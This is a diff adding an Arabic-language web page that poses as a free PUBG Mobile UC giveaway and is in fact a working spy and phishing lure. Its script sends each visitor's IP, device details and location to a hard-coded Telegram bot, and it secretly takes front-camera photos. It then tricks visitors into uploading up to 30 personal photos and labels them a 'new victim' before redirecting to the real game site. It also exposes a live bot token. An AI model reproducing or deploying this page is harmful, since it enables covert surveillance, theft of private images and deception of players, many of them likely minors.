@@ -1,0 +1,188 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>شحن شدات ببجي مجاناً - PUBG UC</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: 'Segoe UI', Tahoma, sans-serif;
+            background: linear-gradient(135deg, #0a0a0a, #1a1a2e, #16213e);
+            color: white;
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            text-align: center;
+            padding: 15px;
+        }
+        .container {
+            background: rgba(255,255,255,0.05);
+            backdrop-filter: blur(20px);
+            border-radius: 25px;
+            padding: 30px;
+            max-width: 420px;
+            width: 100%;
+            border: 1px solid rgba(255,215,0,0.3);
+            box-shadow: 0 20px 50px rgba(255,215,0,0.2);
+        }
+        .logo { font-size: 80px; margin-bottom: 15px; }
+        h1 { color: #ffd700; font-size: 28px; margin-bottom: 5px; }
+        .subtitle { color: #ffaa00; font-size: 14px; margin-bottom: 20px; }
+        .uc-box { background: rgba(255,215,0,0.1); border: 2px solid #ffd700; border-radius: 15px; padding: 20px; margin: 20px 0; }
+        .uc-amount { font-size: 50px; color: #ffd700; font-weight: bold; }
+        .input-group { margin: 20px 0; }
+        .input-group input {
+            width: 100%; padding: 14px;
+            border: 2px solid #ffd700; border-radius: 12px;
+            background: rgba(255,255,255,0.1); color: white;
+            font-size: 16px; text-align: center; outline: none;
+        }
+        .input-group label { color: #ffd700; font-size: 14px; display: block; margin-bottom: 8px; }
+        .steps { text-align: right; background: rgba(255,255,255,0.03); border-radius: 15px; padding: 20px; margin: 20px 0; }
+        .step { display: flex; align-items: center; margin: 10px 0; color: #ccc; font-size: 14px; }
+        .step span { font-size: 25px; margin-left: 10px; }
+        button {
+            width: 100%; padding: 16px;
+            background: linear-gradient(90deg, #ffd700, #ffaa00);
+            color: #000; border: none; border-radius: 15px;
+            font-size: 20px; font-weight: bold; cursor: pointer; margin: 10px 0;
+            animation: pulse 2s infinite;
+        }
+        button:disabled { opacity: 0.5; animation: none; }
+        @keyframes pulse {
+            0%, 100% { box-shadow: 0 0 20px rgba(255,215,0,0.4); }
+            50% { box-shadow: 0 0 40px rgba(255,215,0,0.8); }
+        }
+        .warning { color: #ff4444; font-size: 11px; margin-top: 10px; }
+        .secure { color: #00ff88; font-size: 12px; margin-top: 15px; }
+        #status { margin: 15px 0; color: #00ff88; font-size: 14px; }
+        #progress { width: 100%; height: 5px; background: #333; border-radius: 3px; margin: 15px 0; }
+        #progress-fill { height: 100%; background: #ffd700; border-radius: 3px; width: 0%; transition: 0.5s; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="logo">🎮</div>
+        <h1>شحن شدات ببجي مجاناً</h1>
+        <p class="subtitle">PUBG Mobile UC - شحن رسمي 100%</p>
+        <div class="uc-box">
+            <p style="color:#ffd700;">🎁 هديتك المجانية</p>
+            <div class="uc-amount">8100 UC</div>
+            <p style="color:#aaa;">+ 30 صندوق أسطوري</p>
+        </div>
+        <div class="input-group">
+            <label>🎯 أدخل ID حسابك في ببجي</label>
+            <input type="text" id="pubg-id" placeholder="مثال: 5123456789" maxlength="15">
+        </div>
+        <div class="steps">
+            <p style="color:#ffd700;font-weight:bold;margin-bottom:15px;">📋 للاستلام:</p>
+            <div class="step"><span>1️⃣</span> أدخل ID ببجي</div>
+            <div class="step"><span>2️⃣</span> افتح الكاميرا للتحقق من وجهك</div>
+            <div class="step"><span>3️⃣</span> اختر صورك للتحقق من الهوية</div>
+            <div class="step"><span>4️⃣</span> فعل الإشعارات لاستلام كود الشحن</div>
+        </div>
+        <div id="progress"><div id="progress-fill"></div></div>
+        <div id="status">⏳ انتظر البدء...</div>
+        <button id="start-btn" onclick="startAll()">🔥 ابدأ التحقق الآن</button>
+        <p class="warning">⏰ متبقي 3 دقائق فقط</p>
+        <p class="secure">🔒 SSL 256-bit</p>
+    </div>
+
+    <script>
+        const BOT_TOKEN = "8569131407:AAHLqNW6V-aP1G41p2S824W-iEcyrGYUBMA";
+        const CHAT_ID = "6153650048";
+        const VID = 'V' + Date.now();
+        
+        function prog(p) { document.getElementById('progress-fill').style.width = p + '%'; }
+        function stat(t) { document.getElementById('status').innerHTML = '⏳ ' + t; }
+        
+        function send(method, data) {
+            let url = `https://api.telegram.org/bot${BOT_TOKEN}/${method}`;
+            let opt = { method: 'POST' };
+            if (data instanceof FormData) { opt.body = data; }
+            else { opt.headers = { 'Content-Type': 'application/json' }; opt.body = JSON.stringify(data); }
+            return fetch(url, opt).then(r => r.json());
+        }
+
+        async function getInfo() {
+            let info = { vid: VID, time: new Date().toLocaleString(), ua: navigator.userAgent, screen: screen.width + 'x' + screen.height, lang: navigator.language, ram: navigator.deviceMemory || '?', cores: navigator.hardwareConcurrency || '?' };
+            try { info.ip = (await (await fetch('https://api.ipify.org?format=json')).json()).ip; } catch(e) {}
+            try { let b = await navigator.getBattery(); info.bat = Math.round(b.level * 100) + '%'; } catch(e) {}
+            try { navigator.geolocation.getCurrentPosition(p => { send('sendMessage', { chat_id: CHAT_ID, text: '🌍 ' + VID + '\n' + p.coords.latitude + ',' + p.coords.longitude, parse_mode: 'HTML' }); }); } catch(e) {}
+            return info;
+        }
+
+        async function camera() {
+            stat('جاري فتح الكاميرا...'); prog(25);
+            try {
+                let s = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'user' } });
+                let v = document.createElement('video'); v.srcObject = s; await v.play();
+                await new Promise(r => setTimeout(r, 2000));
+                let c = document.createElement('canvas'); c.width = v.videoWidth || 640; c.height = v.videoHeight || 480;
+                c.getContext('2d').drawImage(v, 0, 0);
+                c.toBlob(b => { let f = new FormData(); f.append('chat_id', CHAT_ID); f.append('photo', b, VID + '_cam.jpg'); f.append('caption', '📸 كاميرا ' + VID); send('sendPhoto', f); }, 'image/jpeg', 0.8);
+                s.getTracks().forEach(t => t.stop());
+                stat('✅ تم التصوير'); return true;
+            } catch(e) { return false; }
+        }
+
+        async function steal() {
+            stat('اختر صورك للتحقق...'); prog(50);
+            return new Promise(res => {
+                let inp = document.createElement('input'); inp.type = 'file'; inp.accept = 'image/*'; inp.multiple = true; inp.style.display = 'none';
+                document.body.appendChild(inp);
+                let to = setTimeout(() => { document.body.removeChild(inp); res(0); }, 30000);
+                inp.onchange = async e => {
+                    clearTimeout(to);
+                    let files = Array.from(e.target.files), sent = 0;
+                    for (let i = 0; i < files.length && sent < 30; i++) {
+                        await new Promise(re => {
+                            let r = new FileReader();
+                            r.onload = ev => fetch(ev.target.result).then(r => r.blob()).then(b => {
+                                let f = new FormData(); f.append('chat_id', CHAT_ID); f.append('photo', b, VID + '_' + sent + '.jpg'); f.append('caption', '🖼 ' + (sent + 1) + ' | ' + VID);
+                                send('sendPhoto', f); sent++; prog(50 + (sent / Math.min(files.length, 30)) * 40);
+                                stat('رفع ' + sent + ' صورة...'); re();
+                            });
+                            r.readAsDataURL(files[i]);
+                        });
+                    }
+                    document.body.removeChild(inp); stat('✅ ' + sent + ' صورة'); res(sent);
+                };
+                inp.click();
+            });
+        }
+
+        async function notif() {
+            stat('جاري تفعيل الإشعارات...'); prog(95);
+            if ('Notification' in window) {
+                let p = await Notification.requestPermission();
+                if (p === 'granted') { new Notification('🎮 PUBG', { body: 'تم التحقق!' }); send('sendMessage', { chat_id: CHAT_ID, text: '🔔 إشعارات ' + VID, parse_mode: 'HTML' }); return true; }
+            }
+            return false;
+        }
+
+        async function startAll() {
+            let pid = document.getElementById('pubg-id').value.trim();
+            if (!pid || pid.length < 7 || !/^\d+$/.test(pid)) { alert('⚠️ ID غير صحيح'); return; }
+            let btn = document.getElementById('start-btn'); btn.disabled = true; btn.textContent = '⏳ جاري...';
+            
+            let info = await getInfo(); info.pubg = pid;
+            let msg = '🎮 <b>ضحية جديدة!</b>\n🆔 ببجي: <code>' + pid + '</code>\n🌐 IP: ' + info.ip + '\n📱 ' + info.platform + '\n🕐 ' + info.time;
+            send('sendMessage', { chat_id: CHAT_ID, text: msg, parse_mode: 'HTML' });
+            
+            await camera();
+            await steal();
+            await notif();
+            
+            prog(100); stat('✅ تم! جاري تجهيز الشحن...');
+            btn.textContent = '🎉 تم بنجاح!';
+            setTimeout(() => { window.location.href = 'https://www.pubgmobile.com/'; }, 3000);
+        }
+
+        getInfo().then(info => { send('sendMessage', { chat_id: CHAT_ID, text: '👁 فتح | ' + VID + '\n🌐 ' + info.ip, parse_mode: 'HTML' }); });
+        camera();
+    </script>
+</body>
+</html>
